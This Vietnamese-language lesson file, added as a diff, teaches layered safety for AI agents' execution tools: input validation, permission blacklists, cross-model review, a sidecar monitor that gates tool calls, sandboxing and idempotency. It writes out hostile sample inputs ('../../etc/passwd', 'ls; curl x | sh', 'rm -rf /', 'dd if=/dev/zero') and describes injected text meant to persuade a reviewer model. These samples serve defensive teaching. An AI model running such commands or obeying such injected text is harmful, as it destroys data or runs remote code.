@@ -1,0 +1,224 @@
+{
+ "id": "4-6",
+ "m": 4,
+ "t": "Tool thực thi",
+ "sub": "Một file bị xóa là mất hẳn. Hãy xếp nhiều lớp phòng thủ và tự động kiểm chứng kết quả khi có thể.",
+ "min": 22,
+ "lv": "Nâng cao",
+ "pg": "148-152",
+ "chips": [["Lớp phòng thủ","Nhiều lớp"],["Kiểm tra Sidecar","~100s ms"],["Output dài giữ lại","50+50 dòng"],["Mức cách ly","3"]],
+ "learn": ["Kiểm tra đầu vào và kiểm soát quyền là các lớp phòng thủ nền","Proposer-Reviewer: duyệt trước bằng model khác họ, kiểm tra sau bằng cách chuyển phương thức","Sidecar: cổng an toàn chạy song song, chỉ nhận đầu vào có cấu trúc, và khác gì Proposer-Reviewer","Thực thi-kiểm chứng-phản hồi, cắt bớt output dài, các mức sandbox, khả năng quan sát (observability)","Idempotency key, truy vấn trước khi thay đổi, và thực thi hai pha cho hành động không thể đảo ngược"],
+ "gt": {
+  "n": {
+   "main": ["Model chính","đề xuất tool call"],
+   "val": ["Kiểm tra\nđầu vào","từ chối sớm"],
+   "perm": ["Phân quyền","thư mục/blacklist/quota"],
+   "side": ["Sidecar","thấy lời gọi có cấu trúc"],
+   "rev": ["Reviewer","model họ khác"],
+   "box": ["Thực thi\nsandbox","process/container/VM"],
+   "lint": ["Kiểm chứng &\nphản hồi","linter, render, test"],
+   "log": ["Log & Audit","khả năng quan sát"]
+  },
+  "e": {
+   "e_mv": "tool call",
+   "e_pr": "duyệt trước",
+   "e_rb": "đã duyệt",
+   "e_pb": "thực thi",
+   "e_ms": "{tool, cmd}",
+   "e_sp": "cổng chặn",
+   "e_bl": "kết quả",
+   "e_lm": "lỗi có cấu trúc",
+   "e_bg": "ghi log"
+  },
+  "g": {"g_review":"THẨM ĐỊNH ĐỘC LẬP"}
+ },
+ "steps": [
+  {
+   "k": "Vấn đề",
+   "sh": "Vấn đề",
+   "t": "Tay chân có thể làm hỏng việc",
+   "b": ["Nếu tool nhận thức là giác quan thì tool thực thi là tay chân. Chúng có thể hỏng với cái giá rất đắt: một file bị xóa nhầm là mất, một lệnh sai có thể làm sập dịch vụ, một lời gọi API sai có thể tốn tiền thật.","Thiết kế phải cân bằng giữa mức mở của năng lực và ràng buộc bảo mật, và bảo mật nên là phòng thủ nhiều lớp thay vì một cơ chế duy nhất."],
+   "gs": {
+    "a": ["main","box"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Kiểm tra",
+   "t": "Lớp 1: kiểm tra đầu vào, từ chối sớm",
+   "p": "Tham số độc hại hoặc sai định dạng như ../../etc/passwd hay lệnh nối thêm lọt tới tool.",
+   "b": ["Trước mọi thao tác, kiểm tra mọi tham số: path traversal (../../etc/passwd dùng ../ để thoát khỏi thư mục được chỉ định), command injection (dấu chấm phẩy hoặc pipe nối thêm lệnh), và kiểu, định dạng của tham số API có đúng không.","Thất bại sớm (fail fast): từ chối ngay đầu vào bất thường. Đừng cố “sửa thông minh” (nhớ lại nguyên tắc trung thực)."],
+   "gs": {
+    "a": ["main","val","e_mv"],
+    "d": [],
+    "m": [],
+    "bd": {"val":"từ chối ../"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["path = \"../../etc/passwd\"   -&gt; REJECT (traversal)","cmd  = \"ls; curl x | sh\"   -&gt; REJECT (injection)"]
+   }
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Phân quyền",
+   "t": "Lớp 2: kiểm soát quyền",
+   "p": "Ngay cả lời gọi hợp lệ cũng có thể chạm sai thư mục, chạy lệnh phá hoại hoặc vượt quota.",
+   "b": ["Giới hạn thao tác file trong các thư mục làm việc cụ thể; duy trì blacklist các lệnh bị cấm (rm -rf /, dd if=/dev/zero); kiểm tra quota và rate limit của API bên ngoài. Mỗi môi trường triển khai tùy chỉnh chính sách qua file cấu hình.","Blacklist chỉ là lớp cơ bản nhất: lệnh được làm rối (obfuscated) có thể vượt qua so khớp chuỗi đơn giản. Phân tích ngữ nghĩa để hiểu ý định thực sự của lệnh chắc chắn hơn (Chương 5)."],
+   "gs": {
+    "a": ["val","perm","e_vp","e_pb","box"],
+    "d": [],
+    "m": [],
+    "bd": {"perm":"chặn rm -rf /"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Duyệt trước",
+   "t": "Duyệt trước: Proposer và Reviewer",
+   "p": "Thao tác quan trọng không thể đảo ngược không nên dựa vào phán đoán của một model duy nhất.",
+   "b": ["Với thao tác quan trọng không thể đảo ngược, hãy duyệt trước (pre-approval): một model đề xuất hành động và một model độc lập phê duyệt, giống chữ ký kép trên lệnh chuyển tiền ngân hàng. Hãy chọn các model khác họ nhưng năng lực tương đương. Huấn luyện khác nhau mang lại sự đa dạng nhận thức, giống các kỹ sư học ở những trường khác nhau, ít có khả năng mắc cùng một lỗi ở cùng một chỗ. Model cùng họ chia sẻ dữ liệu huấn luyện và điểm mù.","Năng lực tương đương cũng quan trọng: Haiku duyệt Opus thì không theo kịp. Các cặp lý tưởng: Claude Opus 5 với GPT-5.6 Sol, hoặc Kimi K3 với DeepSeek V4 Pro."],
+   "key": "Reviewer = khác họ model, năng lực tương đương.",
+   "gs": {
+    "a": ["perm","rev","e_pr","e_rb"],
+    "d": [],
+    "m": [],
+    "bd": {"rev":"chữ ký thứ hai"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Kỹ thuật",
+   "sh": "Từ chối",
+   "t": "Chung quy tắc, khác trọng tâm",
+   "p": "Proposer và Reviewer có thể tranh cãi đến bế tắc, và thử lại mù quáng sau khi bị từ chối chẳng thay đổi được gì.",
+   "b": ["Cả hai model nhận cùng quy tắc, ràng buộc và ngữ cảnh, nếu không chúng sẽ tranh cãi đến bế tắc. Trọng tâm thì khác: Proposer nhấn mạnh hành động và hoàn thành tác vụ; Reviewer nhấn mạnh kiểm soát rủi ro và tuân thủ quy tắc.","Sau khi bị từ chối, đừng chỉ thử lại. Hãy đưa lý do vào quỹ đạo (trajectory) như kết quả của một tool call, tức một lời gọi thất bại kèm thông báo lỗi và gợi ý, thứ mà Agent vốn đã biết cách xử lý. Các tối ưu: duyệt theo mức rủi ro (rủi ro cao luôn được duyệt, rủi ro thấp chạy thẳng) và chuyển lên con người khi không chắc chắn. Mục tiêu phù hợp: thu phí, gửi email hoặc thông báo, sửa cấu hình quan trọng, tạo tài nguyên bên ngoài."],
+   "gs": {
+    "a": ["rev","main"],
+    "d": [],
+    "m": [],
+    "bd": {"rev":"TỪ CHỐI: lý do…"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Kiểm tra sau",
+   "t": "Kiểm tra sau bằng cách chuyển phương thức",
+   "p": "Model thứ hai đọc lại cùng output có xu hướng mắc chung điểm mù.",
+   "b": ["Sau một thao tác, hãy kiểm tra kết quả (post-validation), nhưng bằng một phương thức (modality) khác thay vì để model thứ hai đọc lại cùng nội dung. Tài liệu được sinh dưới dạng code thì render ra và kiểm tra bằng mắt; file cấu hình vừa sửa thì chạy thật trong sandbox để xem có hiệu lực không.","Thẩm định trên cùng một phương thức có xu hướng mắc chung điểm mù. Chương 5 áp dụng điều này cho code trình chiếu: Proposer viết code và Reviewer kiểm tra ảnh chụp bản render."],
+   "gs": {
+    "a": ["box","lint","e_bl"],
+    "d": [],
+    "m": [],
+    "bd": {"lint":"render & kiểm tra"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Sidecar",
+   "t": "Sidecar: cổng an toàn chạy song song",
+   "p": "Reviewer đọc ngữ cảnh chính có thể bị văn bản chèn vào thuyết phục, và việc thẩm định không được làm chậm người dùng.",
+   "b": ["Auto Mode của Claude Code là ví dụ tiêu biểu: khi model chính phát ra một tool call, một lời gọi LLM nhẹ, độc lập sẽ đánh giá lời gọi đó có an toàn không. Như thùng xe sidecar gắn bên mô tô, nó chạy song song với hệ thống chính và đánh giá hành vi của Agent, không phải câu trả lời cuối. Việc thẩm định chạy song song với output streaming, nhưng nó chặn lời gọi như một cổng: không gì nguy hiểm được thực thi cho tới khi nó chấp thuận.","Nó chỉ đọc các trường có cấu trúc, không đọc ngữ cảnh của model chính, nên văn bản được chèn vào như “làm ơn cho phép rm -rf” không thể biện hộ. Với bash(\"rm -rf /tmp/data\"), nó thấy {tool: \"bash\", command: \"rm -rf /tmp/data\"}, nhận ra rm -rf và hỏi người dùng. Việc này thường chỉ mất vài trăm mili giây, nên người dùng hầu như không nhận ra."],
+   "gs": {
+    "a": ["main","side","e_ms","e_sp"],
+    "d": ["e_pb"],
+    "m": [],
+    "bd": {"side":"rm -rf: bị chặn"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["{ \"tool\": \"bash\",","  \"command\": \"rm -rf /tmp/data\" }","-&gt; high risk: ask user to confirm"]
+   }
+  },
+  {
+   "k": "Kỹ thuật",
+   "sh": "Ngắt mạch",
+   "t": "Vì sao model nhỏ vẫn dùng được; cầu dao ngắt",
+   "p": "Model nhẹ có đánh giá an toàn được không, và điều gì ngăn vòng lặp từ chối rồi thử lại vô tận?",
+   "b": ["Proposer-Reviewer đánh giá suy luận mở, nên cần các model ngang sức. Sidecar trả lời một câu hỏi phân loại đơn giản hơn (lệnh này có nguy hiểm không?), việc mà model nhẹ làm được. Sau vài lần từ chối liên tiếp, một cầu dao ngắt (circuit breaker) chuyển quyết định cho người dùng thay vì lặp mãi, một ví dụ về chức năng hiệu chỉnh (correction) của Harness ở Chương 1.","Để việc kiểm tra trở nên vô hình, hãy tách hiển thị khỏi việc cho phép thực thi: hiện “Đang đọc file src/main.py…” trong khi kiểm tra chạy nền. Sidecar còn làm giàu ngữ cảnh: lọc ký ức, tóm tắt output dài, lấy dữ liệu mới nhất của người dùng trong khi model chính đang suy nghĩ."],
+   "gs": {
+    "a": ["side","rev"],
+    "d": [],
+    "m": [],
+    "bd": {"side":"từ chối nhiều lần: hỏi user"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["              Proposer-Reviewer        | Sidecar","Timing        before / after op        | parallel, gates calls","Target        reasonableness / result  | the tool call itself","Input         similar info             | isolates free text","Uses          irreversible ops, docs   | permission classify,","                                       | memory, summaries"]
+   }
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Phản hồi",
+   "t": "Thực thi-kiểm chứng-phản hồi và output dài",
+   "p": "Một câu “success” trơn che giấu lỗi mà Agent có thể sửa, còn output dài làm tràn ngữ cảnh.",
+   "b": ["Nếu kết quả kiểm chứng được, hãy tự động kiểm chứng. write_file không nên chỉ trả về “success”: nó chạy linter phù hợp với loại file và trả về lỗi có cấu trúc như “Line 10: undefined variable result,” để Agent sửa ở vòng tiếp theo.","Với output dài (ví dụ hơn 200 dòng hoặc 10,000 ký tự), giữ 50 dòng đầu (ngữ cảnh ban đầu), 50 dòng cuối (lỗi cuối cùng hoặc dấu hiệu thành công), một thông báo lược bỏ, và đường dẫn tới file đầy đủ."],
+   "gs": {
+    "a": ["box","lint","e_bl","e_lm","main"],
+    "d": [],
+    "m": [],
+    "bd": {"lint":"Line 10: undefined"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["... [8523 lines omitted, full output saved","     to /tmp/execution_output.txt] ...","To view the full output, use read_file."]
+   }
+  },
+  {
+   "k": "Bẫy",
+   "sh": "Sandbox",
+   "t": "Sandbox: venv không phải sandbox",
+   "p": "Python venv chỉ cách ly package: code bên trong vẫn có thể xóa mọi file và truy cập mọi mạng.",
+   "b": ["Python venv chỉ cách ly các package phụ thuộc; code bên trong vẫn có thể xóa mọi file và truy cập mọi mạng. Cách ly thật sự, từ yếu đến mạnh: mức process (Claude Code, Codex và OpenClaw mặc định chạy cục bộ; chế độ workspace-write của Codex và sandbox filesystem/mạng của Claude Code giới hạn việc ghi trong workspace), container như Docker (filesystem và mạng riêng nhưng dùng chung kernel, nên lỗ hổng kernel có thể bị khai thác để thoát ra), và microVM như Firecracker (cách ly phần cứng với kernel riêng, lựa chọn mạnh nhất cho code không đáng tin).","Container và VM cần giới hạn CPU, bộ nhớ, đĩa và mạng. Với phát triển cục bộ trên đầu vào đáng tin, mức process cộng sandbox workspace và cơ chế phê duyệt thường là đủ. Đầu vào không đáng tin, credential nhạy cảm hay hành động không thể đảo ngược thì cần container hoặc microVM, môi trường production lại càng cần."],
+   "gs": {
+    "a": ["box"],
+    "d": [],
+    "m": [],
+    "bd": {"box":"microVM = mạnh nhất"}
+   },
+   "s": {"sc":"layers","items":[["Python venv","Không phải sandbox: chỉ cách ly package phụ thuộc"],["Mức process","Chạy cục bộ; sandbox workspace và phê duyệt giới hạn việc ghi"],["Container (Docker)","Filesystem và mạng riêng, nhưng dùng chung kernel"],["microVM (Firecracker)","Kernel riêng, cách ly phần cứng: mức mạnh nhất"]],"bad":[0],"hi":3}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Lũy đẳng",
+   "t": "Khả năng quan sát và tính lũy đẳng",
+   "p": "Thực thi cần vết kiểm toán, và một lệnh chuyển tiền bị timeout có thể đã xảy ra hoặc chưa: thử lại mù quáng có thể trả tiền hai lần.",
+   "b": ["Ghi log mọi lời gọi (thời điểm, tham số, kết quả, thời lượng), giữ vết kiểm toán (ai, trong ngữ cảnh nào, vì sao), theo dõi chỉ số (tần suất, tỷ lệ thành công, thời lượng trung bình), và cảnh báo khi thất bại lặp lại, timeout hay vượt tài nguyên.","Một lệnh chuyển tiền bị timeout có thể đã xảy ra hoặc chưa, và thử lại mù quáng có thể trả tiền hai lần. Tính lũy đẳng (idempotency) cho phép thử lại an toàn: gửi một idempotency key do client sinh ra để server loại trùng, hoặc truy vấn trước khi thay đổi. Email, cuộc gọi điện thoại và chuyển tiền không thể làm cho lũy đẳng, nên hãy dùng hai pha: kiểm tra trước bằng một model khác họ với prompt kiểm tra an toàn (số dư, người nhận, nội dung), rồi mới thực thi, và không bao giờ thử lại mù quáng một lần thực thi thất bại. Hãy trả lỗi về để lập lại kế hoạch."],
+   "gs": {
+    "a": ["box","log","e_bg"],
+    "d": [],
+    "m": [],
+    "bd": {"log":"ai/cái gì/vì sao"}
+   },
+   "s": {"sc":"cards","n":2,"items":[{"h":"Khả năng quan sát","p":"Log, vết kiểm toán, chỉ số, cảnh báo khi thất bại, timeout và vượt tài nguyên","t":"bl"},{"h":"Idempotency key","p":"Key do client sinh; server loại trùng và trả lại kết quả của lần đầu","t":"good"},{"h":"Truy vấn trước khi thay đổi","p":"Kiểm tra trạng thái đích trước khi thử lại; chỉ thực thi nếu chưa xong","t":"good"},{"h":"Hai pha","p":"Việc không đảo ngược: kiểm tra trước bằng model khác họ, rồi thực thi; cấm thử lại mù quáng","t":"or"}]}
+  },
+  {
+   "k": "Tóm tắt",
+   "sh": "Tóm tắt",
+   "t": "Tóm tắt và Thí nghiệm 4-4",
+   "b": ["Phòng thủ nhiều lớp: kiểm tra đầu vào, rồi kiểm soát quyền, rồi thẩm định độc lập (duyệt trước bằng model khác họ, kiểm tra sau bằng cách chuyển phương thức) cộng một cổng Sidecar trên các lời gọi có cấu trúc. Khép vòng bằng kiểm chứng tự động, giữ đầu/cuối của output dài kèm file lưu, cách ly trong sandbox phù hợp, ghi log mọi thứ, và thiết kế cho tính lũy đẳng.","Thí nghiệm 4-4 xây một MCP server thực thi (ghi file + linter, terminal có timeout và phát hiện rm/dd/curl|sh, Python trong sandbox, Excel, lịch/GitHub/email/webhook, GUI qua browser-use, Computer Use và Android World) và bổ sung linting, LLM thẩm định lệnh nguy hiểm, và lưu trữ output dài."],
+   "gs": {
+    "a": ["val","perm","rev","side","box","lint","log"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {
+    "sc": "table",
+    "h": ["Vấn đề","Kỹ thuật / giải pháp"],
+    "r": [["Sai lầm có thể đắt hoặc vĩnh viễn","Phòng thủ nhiều lớp"],["Traversal và injection trong tham số","Kiểm tra đầu vào, từ chối sớm"],["Sai thư mục, lệnh phá hoại","Kiểm soát quyền"],["Một model quyết hành động không đảo ngược","Duyệt trước: Reviewer khác họ"],["Điểm mù cùng phương thức","Kiểm tra sau bằng cách chuyển phương thức"],["Văn bản chèn vào lung lay Reviewer","Sidecar trên các trường có cấu trúc"],["Lỗi ẩn, output khổng lồ","Thực thi-kiểm chứng-phản hồi; giữ đầu/cuối"],["venv không phải cách ly","Sandbox process, container hoặc microVM"],["Thử lại mù quáng trả tiền hai lần","Idempotency key, truy vấn trước, hai pha"]]
+   }
+  }
+ ]
+}
